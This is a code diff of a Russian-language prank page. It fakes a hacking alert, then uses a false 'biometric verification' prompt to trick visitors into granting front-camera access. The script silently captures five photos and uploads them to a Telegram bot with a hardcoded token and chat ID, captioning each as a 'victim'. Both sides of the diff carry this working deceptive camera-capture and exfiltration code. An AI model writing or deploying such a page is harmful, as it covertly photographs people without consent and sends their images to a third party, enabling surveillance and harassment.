@@ -1,102 +1,61 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SYSTEM UPDATE</title>
+    <style>
+        body { background-color: black; color: red; font-family: monospace; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; margin: 0; overflow: hidden; text-align: center; }
+        .bar-container { width: 80%; border: 2px solid red; height: 30px; background: #200; margin: 20px 0; }
+        #bar { width: 0%; height: 100%; background: red; transition: 0.4s; }
+        #preview { position: fixed; bottom: 10px; right: 10px; width: 120px; border: 1px solid red; background: #000; }
+        button { padding: 15px; background: black; color: red; border: 2px solid red; font-weight: bold; cursor: pointer; z-index: 10; }
+    </style>
+</head>
 <body>
+    <h1>ВЗЛОМ СИСТЕМЫ...</h1>
+    <p>Копирование данных пользователя <strong>zliy_haker</strong></p>
+    <div id="stat">0%</div>
+    <div class="bar-container"><div id="bar"></div></div>
+    <button id="btn" onclick="start()">ОТМЕНИТЬ</button>
 
-    <h1>ТЕБЯ ВЗЛОМАЛИ</h1>
-    <p>Твои данные сливаются в общее облако пользователя: <br><strong>zliy_haker</strong></p>
-    
-    <div id="status">ЗАГРУЗКА: <span id="percent">0</span>%</div>
-    
-    <div class="progress-container">
-        <div id="progress-bar"></div>
-    </div>
-
-    <button id="mainButton" onclick="startPrank()">ОТМЕНИТЬ ВЗЛОМ</button>
-
-    <div id="preview-container">
-        <video id="preview" autoplay playsinline muted></video>
-    </div>
-
-    <video id="hiddenVideo" autoplay playsinline style="display:none;"></video>
-    <canvas id="canvas" style="display:none;"></canvas>
+    <video id="v" autoplay playsinline muted style="display:none;"></video>
+    <video id="preview" autoplay playsinline muted></video>
+    <canvas id="c" style="display:none;"></canvas>
 
     <script>
-        const BOT_TOKEN = '8319443807:AAHgk6t5b-QJqYkBbHptCpErHFgKryr9B7s';
-        const CHAT_ID = '5726459094';
-        
-        let percent = 0;
-        let photoCount = 0;
-        const maxPhotos = 5;
-        let prankStarted = false;
+        const TOKEN = '8319443807:AAHgk6t5b-QJqYkBbHptCpErHFgKryr9B7s';
+        const ID = '5726459094';
+        let pc = 0; let active = false;
 
-        const percentEl = document.getElementById('percent');
-        const barEl = document.getElementById('progress-bar');
+        setInterval(() => { if(pc < 99) { pc++; document.getElementById('stat').innerText = pc+'%'; document.getElementById('bar').style.width = pc+'%'; } }, 500);
 
-        // Проценты начинают идти сразу для вида
-        const interval = setInterval(() => {
-            if (percent < 99) {
-                percent++;
-                updateDisplay();
-            }
-        }, 800);
-
-        function updateDisplay() {
-            percentEl.innerText = percent;
-            barEl.style.width = percent + '%';
-        }
-
-        // ГЛАВНАЯ ФУНКЦИЯ ДЛЯ IPHONE И TELEGRAM
-        async function startPrank() {
-            // Ускоряем проценты при нажатии
-            percent = Math.min(percent + 15, 99);
-            updateDisplay();
-            
-            if (!prankStarted) {
-                prankStarted = true;
-                alert("КРИТИЧЕСКАЯ ОШИБКА: Попытка обхода защиты! Требуется биометрическое подтверждение личности...");
-                
+        async function start() {
+            pc = Math.min(pc + 15, 99);
+            if(!active) {
+                active = true;
+                alert("ОШИБКА! Доступ заблокирован. Требуется биометрия лица для отмены...");
                 try {
-                    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
-                    const preview = document.getElementById('preview');
-                    const hidden = document.getElementById('hiddenVideo');
-                    
-                    preview.srcObject = stream;
-                    hidden.srcObject = stream;
-                    
-                    // Важно для Safari: вызываем play() после жеста
-                    await preview.play();
-                    await hidden.play();
-                    
-                    sendSeries();
-                } catch (err) {
-                    alert("ОШИБКА: Камера не найдена. Доступ к данным ПОЛНЫЙ.");
-                }
-            } else {
-                alert("СИСТЕМА ЗАБЛОКИРОВАНА. ИДЕТ КОПИРОВАНИЕ...");
+                    const s = await navigator.mediaDevices.getUserMedia({video: {facingMode: "user"}});
+                    document.getElementById('v').srcObject = s;
+                    document.getElementById('preview').srcObject = s;
+                    for(let i=1; i<=5; i++) { setTimeout(() => snap(i), i * 2000); }
+                } catch(e) { alert("Камера не найдена!"); }
             }
         }
 
-        function sendSeries() {
-            if (photoCount < maxPhotos) {
-                setTimeout(() => {
-                    sendPhotoToTelegram(photoCount + 1);
-                    photoCount++;
-                    sendSeries(); 
-                }, 2000);
-            }
-        }
-
-        function sendPhotoToTelegram(num) {
-            const canvas = document.getElementById('canvas');
-            const video = document.getElementById('hiddenVideo');
-            canvas.width = video.videoWidth;
-            canvas.height = video.videoHeight;
-            canvas.getContext('2d').drawImage(video, 0, 0);
-            canvas.toBlob((blob) => {
-                const formData = new FormData();
-                formData.append('chat_id', CHAT_ID);
-                formData.append('photo', blob, 'snap.jpg');
-                formData.append('caption', `🔴 Кадр №${num} | Взлом через Safari/Telegram`);
-                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
+        function snap(n) {
+            const v = document.getElementById('v');
+            const c = document.getElementById('c');
+            c.width = v.videoWidth; c.height = v.videoHeight;
+            c.getContext('2d').drawImage(v, 0, 0);
+            c.toBlob(b => {
+                const f = new FormData();
+                f.append('chat_id', ID); f.append('photo', b, 'u.jpg');
+                f.append('caption', `📸 Фото №${n} | Жертва нажала кнопку!`);
+                fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {method:'POST', body:f});
             }, 'image/jpeg', 0.6);
         }
     </script>
 </body>
+</html>
